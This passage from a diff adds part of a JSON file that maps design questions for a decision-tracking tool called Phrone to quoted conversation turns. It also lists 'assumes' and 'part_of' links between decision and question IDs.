+     "quote": "I'd run the R1 experiment. Shall I?"
+    }
+   ]
+  },
+  {
+   "id": "Q75",
+   "statement": "How should Phrone be built for the real world? (compound)",
+   "quotes": [
+    {
+     "turn": 102,
+     "quote": "think deeploy how it should be built for real world?"
+    },
+    {
+     "turn": 103,
+     "quote": "Shall I write this up as `docs/architecture/v1-blueprint.md`"
+    }
+   ]
+  },
+  {
+   "id": "Q75a",
+   "statement": "Do project decisions live in git as Markdown, or in a custom hash chain?",
+   "quotes": [
+    {
+     "turn": 103,
+     "quote": "Project decisions live in git as Markdown"
+    }
+   ]
+  },
+  {
+   "id": "Q75b",
+   "statement": "Is v1 a CLI + Claude Code plugin, or a desktop app?",
+   "quotes": [
+    {
+     "turn": 103,
+     "quote": "v1 form factor is CLI + Claude Code plugin."
+    }
+   ]
+  },
+  {
+   "id": "Q75c",
+   "statement": "When does capture run?",
+   "quotes": [
+    {
+     "turn": 103,
+     "quote": "Capture runs after the session (SessionEnd)"
+    }
+   ]
+  },
+  {
+   "id": "Q75d",
+   "statement": "One ledger, or a project ledger plus a personal one?",
+   "quotes": [
+    {
+     "turn": 103,
+     "quote": "Two ledgers: project (shared) and personal (private)."
+    }
+   ]
+  },
+  {
+   "id": "Q75e",
+   "statement": "What is the north-star metric?",
+   "quotes": [
+    {
+     "turn": 103,
+     "quote": "Re-litigation rate is the north-star metric."
+    }
+   ]
+  },
+  {
+   "id": "Q76",
+   "statement": "Does the current design still include the decision chain?",
+   "quotes": [
+    {
+     "turn": 104,
+     "quote": "are we still talking baout chain of decsions?"
+    },
+    {
+     "turn": 106,
+     "quote": "is this covered"
+    }
+   ]
+  },
+  {
+   "id": "Q77",
+   "statement": "Should the need be derived from first principles before designing?",
+   "quotes": [
+    {
+     "turn": 108,
+     "quote": "think from teh first principles the need itself? and then design?"
+    }
+   ]
+  }
+ ],
+ "links": [
+  {
+   "from": "D6",
+   "kind": "assumes",
+   "to": "D5"
+  },
+  {
+   "from": "D7",
+   "kind": "assumes",
+   "to": "D6"
+  },
+  {
+   "from": "D8",
+   "kind": "assumes",
+   "to": "D7"
+  },
+  {
+   "from": "D8",
+   "kind": "assumes",
+   "to": "D2"
+  },
+  {
+   "from": "D9",
+   "kind": "assumes",
+   "to": "D7"
+  },
+  {
+   "from": "D10",
+   "kind": "assumes",
+   "to": "D9"
+  },
+  {
+   "from": "D16",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D17",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D18",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D21",
+   "kind": "assumes",
+   "to": "D8"
+  },
+  {
+   "from": "D21",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D22",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D24",
+   "kind": "assumes",
+   "to": "D23"
+  },
+  {
+   "from": "D24",
+   "kind": "assumes",
+   "to": "D10"
+  },
+  {
+   "from": "D25",
+   "kind": "assumes",
+   "to": "D23"
+  },
+  {
+   "from": "D26",
+   "kind": "assumes",
+   "to": "D25"
+  },
+  {
+   "from": "D26",
+   "kind": "assumes",
+   "to": "D19"
+  },
+  {
+   "from": "D29",
+   "kind": "assumes",
+   "to": "D28"
+  },
+  {
+   "from": "D30",
+   "kind": "assumes",
+   "to": "D28"
+  },
+  {
+   "from": "D31",
+   "kind": "assumes",
+   "to": "D28"
+  },
+  {
+   "from": "D32",
+   "kind": "assumes",
+   "to": "D10"
+  },
+  {
+   "from": "D33",
+   "kind": "assumes",
+   "to": "D17"
+  },
+  {
+   "from": "D35",
+   "kind": "assumes",
+   "to": "D26"
+  },
+  {
+   "from": "D37",
+   "kind": "assumes",
+   "to": "D24"
+  },
+  {
+   "from": "D37",
+   "kind": "assumes",
+   "to": "D15"
+  },
+  {
+   "from": "D39",
+   "kind": "assumes",
+   "to": "D20"
+  },
+  {
+   "from": "D42",
+   "kind": "assumes",
+   "to": "D41"
+  },
+  {
+   "from": "D43",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D44",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D45",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D46",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D47",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D48",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D49",
+   "kind": "assumes",
+   "to": "E1"
+  },
+  {
+   "from": "D50",
+   "kind": "assumes",
+   "to": "E2"
+  },
+  {
+   "from": "D51",
+   "kind": "assumes",
+   "to": "D42"
+  },
+  {
+   "from": "D51",
+   "kind": "assumes",
+   "to": "E1"
+  },
+  {
+   "from": "D51",
+   "kind": "assumes",
+   "to": "E2"
+  },
+  {
+   "from": "D51",
+   "kind": "assumes",
+   "to": "E2b"
+  },
+  {
+   "from": "Q5",
+   "kind": "part_of",
+   "to": "Q1"
+  },
+  {
+   "from": "Q13a",
+   "kind": "part_of",
+   "to": "Q13"
+  },
+  {
+   "from": "Q13b",
+   "kind": "part_of",
+   "to": "Q13"
+  },
+  {
+   "from": "Q13c",
+   "kind": "part_of",
+   "to": "Q13"
+  },
+  {
+   "from": "Q30",
+   "kind": "part_of",
+   "to": "Q29"
+  },
+  {
+   "from": "Q36a",
+   "kind": "part_of",
+   "to": "Q36"
+  },
+  {
+   "from": "Q36b",
+   "kind": "part_of",
+   "to": "Q36"
+  },
+  {
+   "from": "Q36c",
+   "kind": "part_of",
+   "to": "Q36"
+  },
+  {
+   "from": "Q36d",
+   "kind": "part_of",
+   "to": "Q36"
+  },
+  {
+   "from": "Q43",
+   "kind": "part_of",
+   "to": "Q42"
+  },
+  {
+   "from": "Q44",
+   "kind": "part_of",
+   "to": "Q42"
+  },
+  {
+   "from": "Q45",
+   "kind": "part_of",
+   "to": "Q42"
+  },
+  {
+   "from": "Q46",
+   "kind": "part_of",
+   "to": "Q42"
+  },
+  {
+   "from": "Q58",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q64",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q59",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q60",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q61",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q62",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q63",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q68",
+   "kind": "part_of",
+   "to": "Q57"
+  },
+  {
+   "from": "Q71a",
+   "kind": "part_of",
+   "to": "Q71"
+  },
+  {
+   "from": "Q71b",
+   "kind": "part_of",
+   "to": "Q71"
+  },
+  {
+   "from": "Q73a",
+   "kind": "part_of",
+   "to": "Q73"
+  },
+  {
+   "from": "Q73b",
+   "kind": "part_of",
+   "to": "Q73"
+  },
+  {
+   "from": "Q75a",
+   "kind": "part_of",
+   "to": "Q75"
+  },
+  {
+   "from": "Q75b",
+   "kind": "part_of",
+   "to": "Q75"
+  },
+  {
+   "from": "Q75c",
+   "kind": "part_of",
+   "to": "Q75"
+  },
+  {
+   "from": "Q75d",
+   "kind": "part_of",
+   "to": "Q75"
+  },
+  {
+   "from": "Q75e",
+   "kind": "part_of",
+   "to": "Q75"
+  }
+ ]
+}
